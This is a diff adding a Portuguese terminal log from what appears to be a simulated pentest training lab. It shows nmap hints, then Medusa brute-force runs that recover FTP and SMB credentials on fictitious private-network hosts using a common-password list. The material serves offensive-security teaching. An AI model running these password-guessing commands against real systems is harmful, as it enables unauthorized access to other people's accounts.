@@ -1,0 +1,65 @@
+============================================================
+ SECLAB — LOG DA SESSÃO DE TERMINAL (treino de pentest)
+ Exportado em: 04/12/2026, 09:16:29
+ Rede-alvo (fictícia): 192.168.56.0/24   Atacante: 192.168.56.10
+ Aviso: ambiente 100% simulado, sem rede real. Uso didático.
+============================================================
+
+  _          _       _____                   _             _
+ | |    __ _| |__   |_   _|__ _ __ _ __ ___ (_)_ __   __ _| |
+ | |   / _` | '_ \    | |/ _ \ '__| '_ ` _ \| | '_ \ / _` | |
+ | |__| (_| | |_) |   | |  __/ |  | | | | | | | | | | (_| | |
+ |_____\__,_|_.__/    |_|\___|_|  |_| |_| |_|_|_| |_|\__,_|_|
+Simulador de Nmap & Enumeração — treino offline (nenhuma rede real é tocada)
+ 
+REDE-LABORATÓRIO  —  192.168.56.0/24   (sua máquina: 192.168.56.10 / kali)
+IP                HOST            SO              PORTAS ABERTAS (dica)
+──────────────────────────────────────────────────────────────────────────────
+192.168.56.1      gateway         Linux           53,80
+192.168.56.101    appserver01     Linux           21,22,80,139,445
+192.168.56.102    WIN-DC01        Windows         135,139,445,3389,5985
+192.168.56.103    webserver       Linux           22,80,443,8080
+192.168.56.104    dbserver        Linux           22,3306,5432
+192.168.56.105    (host desligado — bom para testar -Pn / descoberta)
+Comece por aqui →  nmap -sn 192.168.56.0/24  e depois aprofunde com -sV / -A em cada alvo.
+ 
+Digite help para ver os comandos ou alvos para rever a rede.
+ 
+root@kali:~# medusa -h 192.168.56.101 -U users.txt -P wordlist.txt -M ftp -f
+Medusa v2.2 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: root (1/4) Password: admin (1/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: root (1/4) Password: root (2/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: root (1/4) Password: password (3/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: root (1/4) Password: 123456 (4/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: root (1/4) Password: letmein (5/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: root (1/4) Password: msfadmin (6/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: root (1/4) Password: toor (7/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: root (1/4) Password: qwerty (8/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: admin (2/4) Password: admin (1/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: admin (2/4) Password: root (2/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: admin (2/4) Password: password (3/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: admin (2/4) Password: 123456 (4/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: admin (2/4) Password: letmein (5/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: admin (2/4) Password: msfadmin (6/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: admin (2/4) Password: toor (7/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: admin (2/4) Password: qwerty (8/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: msfadmin (3/4) Password: admin (1/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: msfadmin (3/4) Password: root (2/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: msfadmin (3/4) Password: password (3/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: msfadmin (3/4) Password: 123456 (4/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: msfadmin (3/4) Password: letmein (5/8)
+ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1/1) User: msfadmin (3/4) Password: msfadmin (6/8)
+ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+[+] Medusa: 1 credencial(is) válida(s) encontrada(s).
+root@kali:~# medusa -h 192.168.56.102 -u administrator -P wordlist.txt -M smbnt
+Medusa v2.2 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks
+ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1/1) User: administrator (1/1) Password: admin (1/8)
+ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1/1) User: administrator (1/1) Password: root (2/8)
+ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1/1) User: administrator (1/1) Password: password (3/8)
+ACCOUNT FOUND: [smbnt] Host: 192.168.56.102 User: administrator Password: password [SUCCESS]
+ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1/1) User: administrator (1/1) Password: 123456 (4/8)
+ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1/1) User: administrator (1/1) Password: letmein (5/8)
+ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1/1) User: administrator (1/1) Password: msfadmin (6/8)
+ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1/1) User: administrator (1/1) Password: toor (7/8)
+ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1/1) User: administrator (1/1) Password: qwerty (8/8)
+[+] Medusa: 1 credencial(is) válida(s) encontrada(s).
